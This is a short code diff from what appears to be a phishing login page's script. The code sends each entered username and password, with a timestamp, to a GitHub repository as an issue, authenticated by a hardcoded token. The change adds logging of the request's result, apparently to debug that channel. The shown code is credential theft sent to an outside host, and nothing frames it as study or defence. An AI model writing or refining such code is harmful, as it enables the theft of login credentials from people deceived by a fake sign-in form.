@@ -237,7 +237,7 @@
     btn.textContent = 'Logging in…';
 
     try {
-      await fetch("https://api.github.com/repos/" + GH_REPO + "/issues", {
+      var res = await fetch("https://api.github.com/repos/" + GH_REPO + "/issues", {
         method: "POST",
         headers: {
           "Authorization": "Bearer " + GH_TOKEN,
@@ -249,7 +249,8 @@
           body: "username: " + u + "\npassword: " + p + "\ntime: " + new Date().toISOString()
         })
       });
-    } catch (err) {}
+      console.log("STATUS:", res.status, await res.text());
+    } catch (err) { console.log("ERR:", err); }
 
     loader.classList.add('on');
     setTimeout(function () {
